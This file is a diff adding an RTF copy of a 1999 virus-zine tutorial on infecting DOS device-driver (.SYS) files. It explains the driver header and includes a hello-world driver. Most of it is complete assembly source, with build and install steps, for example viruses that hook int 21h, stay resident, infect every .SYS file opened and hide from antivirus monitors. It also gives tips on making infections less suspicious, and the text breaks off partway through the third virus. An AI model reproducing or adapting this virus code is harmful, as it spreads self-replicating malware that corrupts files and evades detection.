@@ -1,0 +1,995 @@
+{\rtf1\ansi\ansicpg1252\deff0\deflang3079{\fonttbl{\f0\fmodern\fprq1\fcharset0 Courier New;}}
+{\colortbl ;\red192\green192\blue192;}
+\viewkind4\uc1\pard\cf1\f0\fs16 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=\par
+\par
+                        DOS DEVICE DRIVER INFECTION\par
+                                    by\par
+                                BLACK JACK\par
+\par
+Most DOS file virii out there infect only COM/EXE files, and this is a\par
+shame, in my opinion, because also SYS files are infected very easy, much\par
+easier as EXEs even. So, first of all, let's have a look at the format of\par
+such a device driver. It is basically a piece of code, like a COM file,\par
+which is loaded into memory by DOS at startup. Similar to a COM file, it\par
+has to fit into one segment, so you're limited to 64K (but this is enough\par
+for a driver anyways). But unlike a COM file, it has no PSP, and so the\par
+program code starts at offset 0. So, if you want to write a device driver\par
+yourself, you have to use model tiny and you should change it to a binary\par
+SYS file with EXE2BIN afterwards, although it is also possible for device\par
+drivers to be EXE format. BTW: Although most device driver files have the\par
+extensions .SYS, it is not needed by DOS, you can name them whatever you\par
+want.But unlike COM files, SYS files have a little header in the beginning,\par
+which is loaded into memory with the rest of the file. This header looks\par
+like the following:\par
+\par
+offset                  meaning                                 type\par
++00h                    address of next driver                  1 far ptr\par
++04h                    attributes of the driver                1 word\par
++06h                    offset of the strategy routine          1 near ptr\par
++08h                    offset of the interrupt routine         1 near ptr\par
++0Ah                    name of driver/number of devices        8 Bytes\par
+total size: 18 bytes\par
+\par
+So it begins with a pointer to the next driver. This is because in DOS all\par
+drivers are part of the device driver chain. In the SYS file, this field\par
+must be set to -1 if DOS should accept it as device driver file, provided\par
+that there is only one driver in the file (it is also possible to have two\par
+or even more drivers in one file - this is also one way of infection, but\par
+wait a bit). If there are more drivers in the file, the offset of this far\par
+pointer must point to it, while the segment remains -1. The second driver\par
+must have a head similar to the first one again, the last driver in the\par
+file must have -1 in both segment and offset part of this pointer.\par
+On loading of the driver, DOS will let this field point to the next driver\par
+in memory. This is very important to know if your virus has its own driver\par
+header, because then you'll have to store the original value somewhere else\par
+in the virus body.\par
+The next field in the header defines the attributes of the device driver,\par
+every bit stands for an attribute. For exmple there is given if the driver\par
+is the NUL-driver, the CLOCK-driver,if it supports certain driver functions\par
+etc. The most important bit is the highest one, because it tells if the\par
+driver is a block or a char device. A block driver is a driver for a disk\par
+drive or something similar with a drive letter, whereas a char driver has a\par
+name and handles some other hardware device. For viral needs, the char\par
+driver is the better choice, so just set this field to 8000h.\par
+And now we come to the truly interesting stuff, the system and interrupt\par
+routines. So here is how DOS calls the device driver: first the strategy\par
+routine is called. DOS gives it the address of a parameter block, which\par
+contains the number of the driver function which should be called and some\par
+extra information in ES:BX. The only thing the strategy routine has to do\par
+now is to save this address from ES:BX into some variables, and then return\par
+to DOS again with a far RET instruction. Later, the interrupt routine is\par
+called, and this is the routine which takes the parameter block and does\par
+something with the information in it: reading from its device or whatever\par
+the function number says. The most important function number for us is\par
+function 0, because this is the init function of the driver, the only\par
+function every driver has to support. The offset of the function number in\par
+the parameter block is +2h, btw. And every function must also return a\par
+return value to DOS; this is also stored in the parameter block at offset\par
++3. The possible return values are:\par
+\par
+\tab 0100h - function succeded\par
+\tab 8102h - function failed\par
+\tab 8103h - function does not exist\par
+\par
+Of course the parameter block contains also tons of other parameters, but\par
+its actual layout and length depend on the specific function that is called\par
+very much; for our viral needs this information is irrelevant.\par
+If you're woundering why there are TWO routines that are called by DOS, but\par
+only one has really to work, the explanation is easy: In the earlier days\par
+of DOS, our friends at microsoft thought about making DOS a multitasking OS\par
+somewhen in the future, and this way of calling a device driver was already\par
+designed for a multitasking DOS. But as we all now, DOS stayed single-task\par
+till the end of its days, and therefore the interrupt routine is always\par
+called immediately after the strategy routine. Useless, but that's just the\par
+way things go.\par
+And finally for the last entry in the .SYS-Header: If the driver is a char\par
+device, this field contains the name with which the driver can be accessed;\par
+its length is 8 bytes, if the name is shorter, it should be filled up with\par
+spaces. If the file contains a block driver, the first byte contains the\par
+number of logical devices that the driver supports, while the remaining\par
+seven bytes are filles with zero bytes.\par
+\par
+To make the actual design of a DOS device driver file more clear to you, I\par
+implemented the best known program of all times as a .SYS-File:\par
+\par
+======= [SYSHELLO.ASM] ====================================================\par
+; "Hello World!" program implemented as .SYS-File\par
+; written as an example for my SYS infection tutorial in LineZer0 #2\par
+;\par
+; compile with:\par
+;\par
+;       TASM /M SYSHELLO\par
+;       TLINK SYSHELLO\par
+;       EXE2BIN SYSHELLO.EXE SYSHELLO.SYS\par
+;\par
+; then include the line device=C:\\path\\syshello.sys in your config.sys file\par
+\par
+.model tiny\par
+.radix 10\par
+.286\par
+\par
+.code\par
+org 0\par
+\par
+dd -1                                           ; a device driver\par
+attrib          dw 1000000000000000b            ; attribs:it's an char drv\par
+strategy        dw offset strategy_proc         ; offset strategy-routine\par
+interrupt       dw offset interrupt_proc        ; offset interrupt-routine\par
+drv_name        db "HELLOSYS"                   ; name of driver\par
+\par
+strategy_proc:\par
+\tab mov cs:datablock_offs, bx       ; save data block\par
+\tab mov cs:datablock_segm, es\par
+\tab retf                            ; return to DOS\par
+\par
+interrupt_proc:\par
+\tab pushf                           ; save registers\par
+\tab pusha\par
+\tab push ds\par
+\tab push es\par
+\par
+\tab push cs                         ; DS=CS\par
+\tab pop ds\par
+\par
+\tab les di, datablock_ptr           ; load data block address to ES:DI\par
+        mov word ptr es:[di+3], 8103h   ; status word: fnct. doesn't exist\par
+\tab cmp byte ptr es:[di+2], 0       ; function number in data block\par
+        jne quit_interrupt_routine      ; if not funct. 0 (init), then exit\par
+\tab\par
+\tab ; dos expects from function 0 of a device driver (init) that it\par
+\tab ; returns its end address as a far pointer at offset 0Eh in the\par
+\tab ; parameter block. The space of the driver in memory can be both\par
+\tab ; bigger and smaller than the .SYS file.\par
+\par
+\tab mov word ptr es:[di+0Eh], offset end_driver\par
+\tab mov word ptr es:[di+10h], cs\par
+\tab\par
+\tab mov ah, 9                       ; display message\par
+\tab mov dx, offset msg\par
+\tab int 21h\par
+\tab\par
+\tab mov word ptr es:[di+3], 100h    ; status: ready\par
+\par
+quit_interrupt_routine:\par
+\par
+\tab pop es                          ; restore registers\par
+\tab pop ds\par
+\tab popa\par
+\tab popf\par
+\tab retf                            ; return to DOS\par
+\par
+datablock_ptr EQU this dword\par
+datablock_offs dw ?\par
+datablock_segm dw ?\par
+\par
+msg db "Hello World!", 0Dh, 0Ah, "$"\par
+\par
+end_driver:\par
+\par
+end\par
+======= [END SYSHELLO.ASM] ================================================\par
+\par
+So now that we know how the .SYS file looks like, it is time to think about\par
+the really interesting part: how to infect it. Don't worry, as I already\par
+pointed out in the introduction, it is not too hard. There are several\par
+approaches, I'll demonstrate you three ones, each with an example.\par
+\par
+\par
+1. Hooking one routine\par
+----------------------\par
+\par
+This is a quite obvious way: you append the virus to the end of the sys\par
+file, and then you manupulate either the pointer to the strategy routine or\par
+to the interrupt routine to point to your virus code - which one you decide\par
+to use is a matter of taste. Don't forget to save the original address!\par
+When the driver is loaded into memory from the CONFIG.SYS and DOS calls its\par
+init function, your virus will get control first. Then you can do what you\par
+want - either search for .SYS files and infect them directly, like Qark of\par
+Vlad did in his Systa virus (published in the april's fool edition of the\par
+Vlad zine) or go resident and hook int 21h to infect .SYS files opened\par
+later, like Vecna/29A did in his SysV virus (published in 29A #3). There's\par
+just an important thing to consider if you decide to go resident via MCBs:\par
+at the point in time when .SYS files are loaded, there is just one big MCB\par
+that fills all conventional memory from the start of the MCB chain to the\par
+TOM. So you need to decrease its size to get place for your own viral home.\par
+But where is this MCB located? Very simple to get, its address is located\par
+in DOS's list of lists. And the location of this list will be returned by\par
+the (undocumented) int 21h function 52h. There are no further parameters\par
+needed, and after the call you'll have the segment address of the first MCB\par
+in the word at es:[bx-2]. If it's not clear to you what I mean yet, just\par
+wait for the example virus.\par
+And after your virus has done its dirty work, you'll need to restore the\par
+original address of the routine you've hooked in the header (you've saved\par
+it somewhere, right?) and jump to that location. To restore the value is\par
+very important if your virus is direct acting or goes memory resident at a\par
+different location (IVT, MCB, TOM...), because otherwise the program\par
+execution would jump to the location of the virus in memory every time the\par
+device driver is called, but the virus won't be there any more - a system\par
+crash is guaranteed. Not needed is it of course if your virus stays TSR\par
+directly after the driver it has infected (which would require to hook the\par
+driver's init call and then change the end address in its parameter block\par
+to be able to stay at that location). But if you decide to stay resident\par
+within the device driver area, I would recommend you to use the second\par
+infection method anyways.\par
+Well, I hope the algorithm is quite clear to you, so I'll let an example\par
+follow. Since I'm too lazy to code an example virus for a tutorial from\par
+scratch it is based on my Pr\'84h- (the MCB code) and Trinity- (the .SYS\par
+infection part) virii. Both were published in LineZer0 zine #1 (get it, if\par
+you're interested in reading a full virus by me utilising .SYS infection!)\par
+\par
+======= [Sysx_I.asm] ======================================================\par
+; Sysxample I virus (c) 1999 by Black Jack /LineZer0 /Metaphase\par
+; written as an example for my SYS infection tutorial in LineZer0 #2\par
+;\par
+; compile with:\par
+;       TASM sysx_I\par
+;       TLINK sysx_I\par
+;\par
+; run the .EXE dropper to install the virus resident into memory. All .SYS\par
+; files opened afterwards will become infected.\par
+\par
+.model tiny\par
+.radix 10\par
+.286\par
+\par
+host_strategy     = 6\par
+virus_length_mem  = ((offset end_virus_mem) - (offset virus_start))\par
+virus_length_file = ((offset end_virus_file) - (offset virus_start))\par
+ping              = "sx"\par
+pong              = "SX"\par
+\par
+.code\par
+org 0\par
+\par
+\tab\par
+virus_start:\par
+\tab pushf                           ; save registers\par
+\tab pusha\par
+\tab push ds\par
+\tab push es\par
+\tab\par
+\tab call get_delta                  ; get delta offset to SI\par
+get_delta:\par
+\tab pop si\par
+\tab sub si, offset get_delta\par
+\par
+\tab mov ax, ping                    ; already resident?\par
+\tab int 21h\par
+\tab cmp ax, pong\par
+\tab JE return                       ; if yes, then restore host\par
+\tab\par
+\tab mov ah, 52h                     ; get DOS list of lists\par
+\tab int 21h\par
+\tab mov dx, es:[bx-2]               ; DX=first MCB segment\par
+\tab mov es, dx                      ; ES=first MCB segment\par
+\par
+entry_1st_gen:\par
+\par
+\tab mov ah, 4Ah                     ; change memory size of our mcb\par
+\tab mov bx, es:[3]                  ; reserved memory size into BX\par
+        sub bx, ((virus_length_mem+15)/16)+1 ;sub length of virus in memory\par
+\tab inc dx                          ; DX=address of first reserved mem\par
+\tab mov es, dx                      ; ES=DX=first reserved memory area\par
+\tab int 21h\par
+\par
+\tab mov ah, 48h                     ; reserve memory for our virus\par
+\tab mov bx, (virus_length_mem+15)/16; virus length in paragraphs\par
+\tab int 21h\par
+\tab\par
+\tab push cs                         ; DS=CS\par
+\tab pop ds\par
+\par
+\tab xor di, di                      ; ES:DI = pointer to destination\par
+\tab mov es, ax                      ; AX=segment address of our mem\par
+\tab mov cx, (virus_length_mem+1)/2  ; length in words\par
+\tab cld                             ; go upwards\par
+\tab rep movsw                       ; copy virus code\par
+\par
+\tab mov ds, ax                      ; set DS to our memory block\par
+\tab dec ax                          ; AX=segment address of our mem\par
+\tab mov es, ax                      ; AX-1=MCB address\par
+\tab mov word ptr es:[1], 8          ; make it a system area\par
+\par
+\tab mov ax, 3521h                   ; get interrupt vector 21h\par
+\tab int 21h\par
+\tab mov int21_segm, es              ; save vector\par
+\tab mov int21_offs, bx\par
+\par
+\tab mov ax, 2521h                   ; set interrupt vector 21h to virus\par
+\tab mov dx, offset new_int21        ; DS:DX=pointer to new routine\par
+\tab int 21h\par
+\par
+\par
+return:\par
+\tab ; mov word ptr cs:[host_strategy], org_strategy\par
+\tab db 2Eh, 0C7h, 06h\par
+\tab dw host_strategy\par
+org_strategy dw exit_1st_gen\par
+\par
+\tab pop es                          ; restore registers\par
+\tab pop ds\par
+\tab popa\par
+\tab popf\par
+\par
+\tab JMP cs:host_strategy            ; jump to host's strategy routine\par
+\par
+\par
+new_int21:\par
+\tab cmp ax, ping                    ; residency check\par
+\tab JNE no_residency_check\par
+\tab mov ax, pong\par
+\tab iret\par
+\tab\par
+no_residency_check:\par
+\tab cmp ah, 6Ch                     ; extended open function\par
+\tab JNE org_int\par
+\tab\par
+\tab pusha                           ; save registers\par
+\tab push ds\par
+\tab push es\par
+\tab\par
+\tab mov ax, 3D02h                   ; open file r/w\par
+\tab mov dx, si\par
+\tab int 21h\par
+\tab JC exit_infect                  ; if error, then exit\par
+\tab xchg bx, ax                     ; handle to BX\par
+\tab\par
+\tab push cs                         ; DS=CS\par
+\tab pop ds\par
+\tab\par
+\tab mov ah, 3Fh                     ; read fileheader\par
+\tab mov cx, 10                      ; length to read\par
+\tab mov dx, offset sys_header_buffer ; DS:DX=pointer to buffer\par
+\tab int 21h\par
+\par
+\tab mov ax, word ptr ds:[offset victim_id]\par
+\tab inc ax                          ; AX=0FFFFh ?\par
+\tab JNZ close_victim                ; close if no real .SYS file\par
+\tab\par
+\tab mov ax, 4202h                   ; move file pointer to EOF\par
+\tab xor cx, cx\par
+\tab cwd                             ; CX:DX=offset new filepointer=0\par
+\tab int 21h\par
+\tab\par
+\tab mov cx, ax                      ; filelength\par
+\tab sub cx, virus_length_file\par
+\tab cmp cx, victim_strategy\par
+\tab JE close_victim                 ; if equal, it's already infected\par
+\tab\par
+        mov cx, victim_strategy         ; save strategy routine of victim\par
+\tab mov org_strategy, cx            ; save it to our data area\par
+        mov victim_strategy, ax         ; and set new strategy rout. to EOF\par
+\par
+\tab mov ah, 40h                     ; append virus body\par
+\tab xor dx, dx                      ; DS:DX=pointer to writebuffer\par
+\tab mov cx, virus_length_file       ; length to write\par
+\tab int 21h\par
+\par
+\tab mov ax, 4200h                   ; move file pointer to BOF\par
+\tab xor cx, cx\par
+\tab cwd                             ; CX:DX=offset new filepointer=0\par
+\tab int 21h\par
+\tab\par
+\tab mov ah, 40h                     ; write new header\par
+\tab mov cx, 10                      ; length to write\par
+\tab mov dx, offset sys_header_buffer\par
+\tab int 21h                         ; DS:DX=pointer to write buffer\par
+\tab\par
+close_victim:\par
+\tab mov ah, 3Eh                     ; close file\par
+\tab int 21h\par
+exit_infect:\par
+\tab pop es                          ; restore registers\par
+\tab pop ds\par
+\tab popa\par
+\tab\par
+org_int:\par
+\tab\tab\tab db 0EAh         ; jmp far\par
+int21_offs              dw ?\par
+int21_segm              dw ?\par
+\par
+copyright    db "[Sysxample I virus by Black Jack /LineZer0 /Metaphase]", 0\par
+\par
+end_virus_file:\par
+\par
+sys_header_buffer:\par
+victim_id               dd ?            ; SYS file id (-1)\par
+victim_attrib           dw ?            ; attributes\par
+victim_strategy         dw ?            ; offset strategy-routine\par
+victim_interrupt        dw ?            ; offset interrupt-routine\par
+\par
+end_virus_mem:\par
+\par
+\par
+; ----- the rest is just first generation dropper code --------------------\par
+\par
+dropper:\par
+\tab pushf                           ; save registers\par
+\tab pusha\par
+\tab push ds\par
+\tab push es\par
+\par
+\tab xor si, si                      ; delta offset for 1st generation\par
+\tab mov dx, es\par
+\tab dec dx\par
+\tab mov es, dx                      ; ES=DX=our MCB address\par
+\tab\par
+\tab jmp entry_1st_gen               ; enter virus code\par
+\par
+exit_1st_gen:\par
+\tab push cs                         ; DS=CS\par
+\tab pop ds\par
+\tab\par
+\tab mov ah, 9                       ; display message\par
+\tab mov dx, offset message\par
+\tab int 21h\par
+\par
+\tab mov ax, 4C00h                   ; quit\par
+\tab int 21h\par
+\par
+message db "Black Jack's Sysxample I virus was released into memory."\par
+        db 0AH, 0Dh, "$"\par
+\par
+end dropper\par
+======= [END Sysx_I.asm] ==================================================\par
+\par
+\par
+2. Adding a second driver to the file\par
+-------------------------------------\par
+\par
+This method was described first by Dark Angel/PS in a very good article in\par
+40hex #9. His idea was to mess with the pointer to the next driver. As I\par
+already explained before, it is possible for a single .SYS file to contain\par
+two or even more device drivers. So what can we do? We make our virus a\par
+full driver with an own header, a strategy routine and an interrupt\par
+routine. Then we append it to another .SYS file and point the next driver\par
+fild in its header to our own header. When this file is loaded from the\par
+CONFIG.SYS, DOS will first call the init routines of all drivers in the\par
+file one after the other. So our virus will recieve control when its init\par
+function is called by DOS. Then we hook int 21h and stay resident right\par
+where we are by telling DOS our end address in memory in our parameter\par
+block. Of course you could also infect direct acting or go resident\par
+somewhere else, but why, if you can stay resident that simple? Also you\par
+stay resident with your host, and when you view the memory with a memory\par
+mapping tool, you won't see an area where the virus is located, you'll just\par
+see that the area where the host is has increased - definitely less suspic-\par
+ious than MCB residency. Also AV watchdogs won't catch anything suspicious,\par
+because the virus goes resident like any other device driver - not to say\par
+the many AV TSRs will be loaded after our virus anyways. But unfortunately\par
+this method has also some big disadvantages: the host will get control\par
+BEFORE our virus! And if it uses some uninitalised variables in its heap,\par
+our virus will get overwritten, and the system will crash. And since there\par
+are quite many device drivers that use a heap, this method is *VERY* un-\par
+stable. :-( Another little problem is that the size of a device driver in\par
+memory is not always the same than its size on disk. Just think of\par
+HIMEM.SYS, that is 30KB on disk, but just about 1KB in memory. If it\par
+would get infected this way, its size in memory would be 30KB again,\par
+because the virus decides that the memory has to stay reserved to its end,\par
+and unfortunately its at the end of the file and there are 29KB of crap\par
+that is not used any more between it and the resident part of its host.\par
+\par
+======= [SYSX_II.ASM] =======================================================\par
+; Sysxample II virus (c) 1999 by Black Jack /LineZer0 /Metaphase\par
+; written as an example for my SYS infection tutorial in LineZer0 #2\par
+;\par
+; compile with:\par
+;       TASM sysx_II\par
+;       TLINK sysx_II\par
+;       EXE2BIN sysx_II.exe sysx_II.sys\par
+;\par
+; install the resulting .SYS file in your CONFIG.SYS. All .SYS files opened\par
+; afterwards will become infected.\par
+;\par
+; WARNING: this virus is very unstable and will corrupt many files it\par
+; infects. This is not a bug though, but a result of the used infection\par
+; method. Blame Dark Angel, not me!\par
+\par
+length_virus_header = start_virus_body - start_header\par
+length_virus_body   = end_virus - start_virus_body\par
+ping                = "sx"\par
+pong                = "SX"\par
+\par
+.model tiny\par
+.radix 10\par
+.286\par
+.code\par
+org 0\par
+start_header:\par
+\tab\tab dd -1                   ; .SYS file with one driver\par
+attrib          dw 8000h                ; attributes:it's an char drv\par
+strategy        dw offset strategy_proc ; offset strategy-routine\par
+interrupt       dw offset interrupt_proc ; offset interrupt-routine\par
+start_virus_body:\par
+drv_name        db "SYSXAMPL"           ; name of driver\par
+\par
+strategy_proc:\par
+\tab push si                         ; save SI\par
+\tab\par
+\tab call strategy_delta             ; get delta offset\par
+strategy_delta:\par
+\tab pop si\par
+\tab sub si, offset strategy_delta\par
+\par
+\tab mov cs:[si+offset datablock_offs], bx   ; save address of\par
+\tab mov cs:[si+offset datablock_segm], es   ; parameter block\par
+\tab\par
+\tab pop si                          ; restore SI\par
+\tab retf                            ; return to DOS\par
+\par
+\par
+interrupt_proc:\par
+\tab pushf                           ; save registers\par
+\tab pusha\par
+\tab push ds\par
+\tab push es\par
+\par
+\tab push cs                         ; DS=CS\par
+\tab pop ds\par
+\tab\par
+\tab call interrupt_delta            ; get delta offset\par
+interrupt_delta:\par
+\tab pop si\par
+\tab sub si, offset interrupt_delta\par
+\tab\par
+\tab les di, [si+datablock_ptr]\par
+        mov word ptr es:[di+3], 8103h   ; status word: funct. doesn't exist\par
+\tab cmp byte ptr es:[di+2], 0       ; function number in data block\par
+\tab jne quit_interrupt_routine\par
+\par
+\tab mov word ptr es:[di+3], 100h    ; status: ready\par
+\tab lea ax, [si+end_virus]\par
+\tab mov word ptr es:[di+14], ax     ; offset of end address of driver\par
+\tab mov word ptr es:[di+16], cs     ; segment of end address of driver\par
+\tab\tab\tab\tab\tab ; the virus always stays resident,\par
+                                        ; because this makes it a little\par
+                                        ; bit more stable\par
+                                        ; (but don't ask me why).\par
+\par
+\tab mov ax, ping                    ; residency check\par
+\tab int 21h\par
+\tab cmp ax, pong\par
+        JE quit_interrupt_routine       ; don't hook int21h if already TSR\par
+\tab\par
+\tab mov ax, 3521h                   ; get interrupt vector 21h\par
+\tab int 21h\par
+\tab mov [si+offset int21_segm], es  ; save vector\par
+\tab mov [si+offset int21_offs], bx\par
+\par
+\tab mov ax, 2521h                   ; set interrupt vector 21h to virus\par
+\tab lea dx, [si+new_int21h]         ; DS:DX=pointer to new routine\par
+\tab int 21h\par
+\par
+quit_interrupt_routine: \par
+\tab pop es                          ; restore registers\par
+\tab pop ds\par
+\tab popa\par
+\tab popf\par
+\tab\par
+\tab retf                            ; return to DOS\par
+\par
+datablock_ptr EQU this dword\par
+datablock_offs dw ?\par
+datablock_segm dw ?\par
+\par
+new_int21h:\par
+\tab cmp ax, ping                    ; Are-you-there function\par
+\tab JNE not_see_if_there\par
+\tab mov ax, pong\par
+\tab IRET\par
+\tab\par
+not_see_if_there:\par
+\tab pusha                           ; save registers\par
+\tab push ds\par
+\tab push es\par
+\par
+\tab cmp ah, 6Ch                     ; extended open function?\par
+        JNE exit_infect                 ; if not, return to original int21h\par
+\par
+\tab mov dx, si                      ; DS:SI=Pointer to filename\par
+\par
+\tab call infect_delta               ; get delta offset\par
+infect_delta:\par
+\tab pop si\par
+\tab sub si, offset infect_delta\par
+\par
+\tab mov ax, 3D02h                   ; open victim (read/write)\par
+\tab int 21h\par
+\tab JC exit_infect                  ; if error, then quit\par
+\tab xchg bx, ax                     ; filehandle to BX\par
+\tab\par
+\tab push cs                         ; DS=CS\par
+\tab pop ds\par
+\par
+\tab mov ah, 3Fh                     ; read first two bytes of victim\par
+\tab mov cx, 2\par
+\tab lea dx, [si+sys_id]\par
+\tab int 21h\par
+\tab\par
+        mov ax, [si+sys_id]             ; a true, uninfected .SYS file?\par
+\tab inc ax                          ; if so, the first word will be -1\par
+\tab JNZ close_file                  ; if not, close it and quit\par
+\tab\par
+\tab mov ax, 4202h                   ; set filepointer to EOF\par
+\tab xor cx, cx\par
+\tab cwd\par
+\tab int 21h\par
+\tab\par
+\tab mov [si+sys_id], ax             ; save length of file (offset to\par
+\tab\tab\tab\tab\tab ; appended virus)\par
+\par
+        sub ax, si                      ; SI=delta ofs=length of our host\par
+\tab\par
+        mov dx, [si+offset strategy]    ; ofs strategy routine in this host\par
+\tab add dx, ax\par
+        mov [si+offset new_strategy], dx; ofs strategy routine for new host\par
+\par
+\tab mov dx, [si+offset interrupt]   ; same for interrupt routine offset\par
+\tab add dx, ax\par
+\tab mov [si+offset new_interrupt], dx\par
+\tab\par
+\tab mov ah, 40h                     ; append our new virus .SYS header\par
+\tab mov cx, length_virus_header\par
+\tab lea dx, [si+new_header]\par
+\tab int 21h\par
+\par
+\tab mov ah, 40h                     ; append virus body\par
+\tab mov cx, length_virus_body\par
+\tab lea dx, [si+offset start_virus_body]\par
+\tab int 21h \par
+\par
+\tab mov ax, 4200h                   ; move filepointer to BOF\par
+\tab xor cx, cx\par
+\tab cwd\par
+\tab int 21h\par
+\par
+\tab mov ah, 40h                     ; write offset to virus as next\par
+\tab mov cx, 2                       ; device pointer to the host header\par
+\tab lea dx, [si+sys_id]\par
+\tab int 21h\par
+\tab\par
+close_file:\par
+\tab mov ah, 3Eh                     ; close the victim\par
+\tab int 21h\par
+\tab\par
+exit_infect:    \par
+\tab pop es                          ; restore registers\par
+\tab pop ds\par
+\tab popa\par
+\par
+\tab\tab db 0EAh                 ; jump to original int 21h\par
+org_int21h      EQU this dword\par
+int21_offs      dw ?\par
+int21_segm      dw ?\par
+\par
+sys_id          dw ?                    ; buffer for next device pointer\par
+\par
+new_header:\par
+\tab\tab dd -1                   ; .SYS file with one driver\par
+\tab\tab dw 8000h                ; attributes: char device\par
+new_strategy    dw offset strategy_proc ; offset strategy-routine\par
+new_interrupt   dw offset interrupt_proc ; offset interrupt-routine\par
+\par
+copyright   db "[Sysxample II virus by Black Jack /LineZer0 /Metaphase]", 0\par
+\par
+end_virus:\par
+\par
+end\par
+======= [END SYSX_II.ASM] =================================================\par
+\par
+\par
+3. Prepending a new driver to the file\par
+--------------------------------------\par
+\par
+As we have seen, Dark Angel's method is basically a good idea with some\par
+nice advantages, although it also has some severe problems. I've thought a\par
+bit about the problem and have found another infection way that is quite\par
+similar to Dark Angel's method, but doesn't have the mentioned problems. The\par
+solution is simple: the virus is a full device driver again, but we do not\par
+append it to the victim, but we prepend it and shift the host back. Then we\par
+let the next device pointer of our virus, which is the first driver in the\par
+file now, point to the header of the host. Of course all offsets in the\par
+victim will be shifted back then. But there's a simple solution for that\par
+too: Simply set the strategy- and interrupt-routine to a far jump that you\par
+relocate yourself. This jump must have as segment entry the starting\par
+segment of the host (so you have to make sure that the size of your virus\par
+is a multiple of 16) and as offset the regular address of the routine from\par
+the header of the uninfected host.\par
+This method has all advantages of Dark Angel's method (going resident as a\par
+regular device driver, the virus gets actice before most TSR AVs), but it\par
+also solves its problems, the virus will get active before the host and is\par
+not in its heap. Also the unused garbage after the host won't stay in mem.\par
+The only slight disadvantage is that the virus has to stay memory resident\par
+in any case, because it is the first device in the file, but this should\par
+not matter too much if your virus isn't too huge.\par
+A final tip: it would be a good idea to copy the name of the host device\par
+into the header of your virus device to make it less suspicious. This was\par
+not done in the example virus, but that's why it is called an example.\par
+\par
+======= [SYSX_III.ASM] ====================================================\par
+; Sysxample III virus (c) 1999 by Black Jack /LineZer0 /Metaphase\par
+; written as an example for my SYS infection tutorial in LineZer0 #2\par
+;\par
+; compile with:\par
+;       TASM sysx_III\par
+;       TLINK sysx_III\par
+;       EXE2BIN sysx_III.exe sysx_III.sys\par
+;\par
+; install the resulting .SYS file in your CONFIG.SYS. All .SYS files opened\par
+; afterwards will become infected.\par
+;\par
+; PLEASE NOTE: This virus needs to allocate memory every time it infects.\par
+; And so it won't be able to replicate if no memory is available. Since it\par
+; can use UMBs, make sure they are available, to ensure the virus has the\par
+; memory it needs to infect.\par
+\par
+length_sys_header   = start_virus_body - start_header\par
+length_virus_body   = end_virus - start_virus_body\par
+ping                = "sx"\par
+pong                = "SX"\par
+\par
+.model tiny\par
+.radix 10\par
+.286\par
+.code\par
+org 0\par
+start:\par
+start_header:\par
+sys_id          dw -1                   ; .SYS file with one driver\par
+\tab\tab dw -1                   ;   "   "    "    "    "\par
+start_virus_body:\par
+attrib          dw 8000h                ; attributes:it's an char drv\par
+strategy        dw offset strategy_proc ; offset strategy-routine\par
+interrupt       dw offset interrupt_proc ; offset interrupt-routine\par
+drv_name        db "SYSXAMPL"           ; name of driver\par
+\par
+\par
+strategy_proc:\par
+\tab mov cs:datablock_offs, bx       ; save address of parameter block\par
+\tab mov cs:datablock_segm, es\par
+\tab retf                            ; return to DOS\par
+\par
+interrupt_proc:\par
+\tab pushf                           ; save registers\par
+\tab pusha\par
+\tab push ds\par
+\tab push es\par
+\par
+\tab push cs                         ; DS=CS\par
+\tab pop ds\par
+\tab\par
+\tab les di, datablock_ptr           ; get data block address to ES:DI\par
+        mov word ptr es:[di+3], 8103h   ; status word: funct. doesn't exist\par
+\tab cmp byte ptr es:[di+2], 0       ; function number in data block\par
+\tab jne quit_interrupt_routine      ; quit if not init function\par
+\par
+\tab mov word ptr es:[di+3], 100h    ; status: ready\par
+\tab mov word ptr es:[di+16], cs     ; segment of end address of driver\par
+        mov word ptr es:[di+14], offset end_virus ; offset of end of driver\par
+\par
+\tab mov ax, cs                      ; fix up the far jumps to the\par
+\tab add ax, ((end_virus-start+15) / 16)   ; routines of the host\par
+\tab mov host_strat_segm, ax\par
+\tab mov host_intr_segm, ax\par
+\par
+\tab mov ax, ping                    ; residency check\par
+\tab int 21h\par
+\tab cmp ax, pong\par
+\tab JE quit_interrupt_routine       ; quit if already resident\par
+\par
+\tab mov ax, 3521h                   ; get interrupt vector 21h\par
+\tab int 21h\par
+\tab mov int21_segm, es              ; save vector\par
+\tab mov int21_offs, bx\par
+\par
+\tab mov ax, 2521h                   ; set interrupt vector 21h to virus\par
+\tab mov dx, offset new_int21h       ; DS:DX=pointer to new routine\par
+\tab int 21h\par
+\tab\par
+quit_interrupt_routine:\par
+\tab pop es                          ; restore registers\par
+\tab pop ds\par
+\tab popa\par
+\tab popf\par
+\tab\par
+\tab retf                            ; return to DOS\par
+\par
+; ----- INT 21h HOOK ------------------------------------------------------\par
+\par
+new_int21h:\par
+\tab cmp ax, ping                    ; Are-you-there function\par
+\tab JNE not_see_if_there\par
+\tab mov ax, pong\par
+\tab IRET\par
+\tab\par
+not_see_if_there:\par
+\tab cmp ah, 6Ch                     ; extended open function?\par
+\tab JE infect\par
+        JMP original_int21h             ; if not, return to original int21h\par
+\tab\par
+infect:\par
+\tab pusha                           ; save registers\par
+\tab push ds\par
+\tab push es\par
+\par
+\tab mov ax, 5803h                   ; use UMBs\par
+\tab mov bx, 1\par
+\tab int 21h\par
+\par
+\tab mov ax, 3D02h                   ; open victim (read/write)\par
+\tab mov dx, si                      ; DS:SI=Pointer to filename\par
+\tab int 21h\par
+\tab xchg bx, ax                     ; filehandle to BX\par
+\tab\par
+\tab mov ax, 4202h                   ; move filepointer to EOF\par
+\tab\tab\tab\tab\tab ; to get victims length\par
+\tab xor cx, cx                      ; CX=0\par
+\tab cwd                             ; DX=0\par
+\tab int 21h\par
+\tab\par
+\tab mov cs:host_length, ax          ; save length of host\par
+\par
+\tab push bx                         ; save file handle\par
+\tab\par
+\tab xchg bx, ax                     ; BX=length of host\par
+\tab shr bx, 4                       ; convert to paragraphs\par
+\tab inc bx                          ; round up\par
+\tab mov ah, 48h                     ; allocate memory block, big enough\par
+\tab int 21h                         ; to read the whole host\par
+\tab\par
+\tab pop bx                          ; restore file handle\par
+\tab\par
+\tab JC close_file                   ; quit if not enough mem available\par
+\tab\par
+\tab push ax                         ; save segment adress if our memory\par
+\tab\par
+\tab mov ds, ax                      ; set DS to our memory block\par
+\tab\par
+\tab mov ax, 4200h                   ; set file pointer to BOF\par
